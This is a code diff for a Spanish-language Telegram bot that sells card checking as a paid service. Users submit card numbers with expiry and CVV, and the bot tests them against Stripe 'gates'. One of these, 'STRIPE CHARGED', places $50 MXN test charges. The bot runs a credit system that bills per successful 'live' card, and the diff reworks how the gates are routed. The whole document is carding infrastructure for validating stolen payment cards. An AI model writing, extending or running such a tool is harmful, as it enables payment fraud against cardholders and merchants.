-@bot.message_handler(commands=['stop', 'detener', 'parar'])
+@bot.message_handler(commands=["stop", "detener", "parar"])
 def cmd_stop_proceso(message):
     user_id = message.from_user.id
     chat_id = message.chat.id
-
-    with charged_gate.estado_lock:
-        if charged_gate.estado["en_progreso"]:
-            charged_gate.estado["detener"] = True
-            charged_gate.estado["en_progreso"] = False
-            while not charged_gate.cola_tareas.empty():
-                try:
-                    charged_gate.cola_tareas.get_nowait()
-                    charged_gate.cola_tareas.task_done()
-                except queue.Empty:
-                    break
-            bot.send_message(chat_id, "🛑 <b>El proceso STRIPE CHARGED ha sido detenido por el usuario.</b>", parse_mode="HTML")
-            notificar_propietario(f"🛑 <b>Proceso STRIPE CHARGED detenido manualmente</b> por @{message.from_user.username or 'Anonimo'}")
-            notificar_usuarios_en_espera()
-            return
 
     with estado_lock:
         if not estado["en_progreso"]:
@@ -843,7 +802,7 @@ def cmd_stop_proceso(message):
     bot.send_message(chat_id, "🛑 <b>El proceso ha sido detenido por el usuario.</b>", parse_mode="HTML")
     resumen_texto = generar_resumen_proceso(user_id)
     bot.send_message(chat_id, resumen_texto, parse_mode="HTML")
-    
+
     notificar_propietario(f"🛑 <b>Proceso detenido manualmente</b> por @{message.from_user.username or 'Anonimo'}")
     notificar_usuarios_en_espera()
 
@@ -858,29 +817,31 @@ def callback_listener(call):
     except Exception:
         pass
 
-    if call.data == "btn_check_ccs":
-        solicitar_datos_ccs(chat_id, user_id)
-    elif call.data == "btn_stripe_charged":
-        charged_gate.solicitar_datos_ccs(chat_id, user_id)
+    if call.data == "btn_gate_stripe_api":
+        solicitar_datos_ccs(chat_id, user_id, "stripe_api")
+    elif call.data == "btn_gate_ecopil":
+        solicitar_datos_ccs(chat_id, user_id, "ecopil")
     elif call.data == "btn_saldo":
         saldo = obtener_saldo(user_id)
-        bot.send_message(chat_id, f"💰 Tienes <b>{saldo}</b> créditos disponibles.", parse_mode="HTML")
+        bot.send_message(chat_id, f"💰 Tienes <b>{formatear_saldo(saldo)}</b> créditos disponibles.", parse_mode="HTML")
     elif call.data == "btn_instrucciones":
         inst = (
-            "📖 <b>GUÍA Y SISTEMA DE CRÉDITOS</b>\n\n"
-            "💳 <b>Gates Activos:</b> Stripe API & STRIPE CHARGED ($50 MXN)\n"
-            "⚡ <b>Velocidad:</b> Ultra rápida por Peticiones HTTP.\n\n"
+            "📖 <b>GUÍA Y SISTEMA DE CRÉDITOS (2 GATES)</b>\n\n"
+            "1️⃣ <b>CHECK_CCS (API STRIPE):</b>\n"
+            "• ✅ <b>SUCCESS:</b> 4 créditos\n"
+            "• ❌ <b>FAIL:</b> GRATIS (0 créditos)\n\n"
+            "2️⃣ <b>STRIPE CHARGED ($50 MXN):</b>\n"
+            "• ✅ <b>SUCCESS:</b> 5 créditos (Cargo $50 MXN)\n"
+            "• ❌ <b>FAIL:</b> 0.5 créditos\n\n"
             "📌 <b>FORMATO ACEPTADO:</b>\n"
-            "Puedes enviar una tarjeta o un archivo <code>.txt</code> en formato:\n"
-            "<code>CC|MM|AAAA|CVV</code>\n\n"
-            "💡 <i>Si tus datos no están limpios, usa el botón '📌 Formato Correcto' o entra a @filtro_carbon_bot para ordenarlos automáticamente.</i>\n\n"
-            "💰 <b>REGLAS DE COBRO DE CRÉDITOS:</b>\n"
-            "• 🎁 <b>Bono de Bienvenida:</b> 40 créditos gratis al registrarte.\n"
-            "• ✅ <b>Éxito (SUCCESS):</b> 4 créditos en API Stripe | 5 créditos en STRIPE CHARGED.\n"
-            "• ❌ <b>Fallo (FAIL):</b> 0 créditos en API Stripe | 0.5 créditos en STRIPE CHARGED.\n"
-            "• ⏳ <b>Expiradas / Formato Inválido:</b> Se descartan automáticamente antes de procesar sin costo.\n\n"
+            "Envía una tarjeta o archivo <code>.txt</code> en formato:\n"
+            "<code>CC|MM|AAAA|CVV</code>\n"
+            "💡 <i>Ordena listas desordenadas en @filtro_carbon_bot</i>\n\n"
+            "🎁 <b>Bono de Bienvenida:</b> 40 créditos gratis al registrarte.\n"
+            "⏳ <b>Expiradas / Formato Inválido:</b> Se descartan sin costo.\n\n"
             "🔍 <b>COMANDOS DISPONIBLES:</b>\n"
-            "• /id (o /me) ➔ Muestra tu ID, usuario y créditos."
+            "• /id (o /me) ➔ Muestra tu ID, usuario y créditos.\n"
+            "• /stop ➔ Detiene el lote en curso."
         )
         bot.send_message(chat_id, inst, parse_mode="HTML")
     elif call.data == "btn_avisar":
@@ -890,13 +851,6 @@ def callback_listener(call):
 
 
 if __name__ == "__main__":
-    charged_gate.bot = bot
-    charged_gate.PROPIETARIO_ID = PROPIETARIO_ID
-    charged_gate.ARCHIVO_CLIENTES = ARCHIVO_CLIENTES
-    charged_gate.LIVES_FILE = LIVES_FILE
-    charged_gate.FAIL_FILE = FAIL_FILE
-
     threading.Thread(target=worker_principal, daemon=True, name="Worker-HTTP").start()
-    threading.Thread(target=charged_gate.worker_principal, daemon=True, name="Worker-Stripe-Charged").start()
-    print("🤖 Bot de Telegram (Railway Ready) en marcha...")
+    print("🤖 Bot Multi-Gate (Railway Ready) en marcha...")
     bot.infinity_polling(timeout=20, long_polling_timeout=10)
